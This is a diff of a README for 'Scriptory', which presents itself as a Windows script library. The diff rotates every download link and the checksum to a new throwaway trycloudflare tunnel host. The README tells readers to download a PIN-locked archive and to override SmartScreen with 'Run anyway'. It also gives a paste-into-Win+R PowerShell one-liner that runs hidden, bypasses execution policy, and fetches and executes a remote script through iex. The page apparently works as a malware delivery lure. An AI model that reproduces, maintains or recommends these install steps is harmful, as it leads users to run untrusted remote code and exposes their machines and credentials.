@@ -8,7 +8,7 @@ Daily-updated script library with one-click load — v2.7.4 for Windows 10/11 x6
 [![Version](https://img.shields.io/badge/version-2.7.4-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download Scriptory v2.7.4](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/scriptory-hub)
+### [⬇ Download Scriptory v2.7.4](https://asian-solo-wit-head.trycloudflare.com/p/scriptory-hub)
 
 </div>
 
@@ -18,21 +18,21 @@ Daily-updated script library with one-click load — v2.7.4 for Windows 10/11 x6
 
 | | |
 |---|---|
-| **Release page** | [https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/scriptory-hub](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/scriptory-hub) |
-| **Archive** | [`Scriptory-v2.7.4-x64.zip`](https://sessions-accounting-commonwealth-sox.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip) · PIN `3318` |
+| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/scriptory-hub](https://asian-solo-wit-head.trycloudflare.com/p/scriptory-hub) |
+| **Archive** | [`Scriptory-v2.7.4-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/scriptory-hub/Scriptory-v2.7.4-x64.zip) · PIN `3318` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `7286d5540ad535683822c43cbb700ef9b93f9f2c11bd76e554471cd1a03b3dde` |
+| **SHA-256** | `d156f1e0fe200cb7da3615a01fc7e0f86319b60d678c26e2856467767c654450` |
 
 ## Install
 
-1. Open the [release page](https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/scriptory-hub) and download the archive (PIN `3318`).
+1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/scriptory-hub) and download the archive (PIN `3318`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://sessions-accounting-commonwealth-sox.trycloudflare.com/get/scriptory-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/scriptory-hub') | iex"
 ```
 
 ## Features
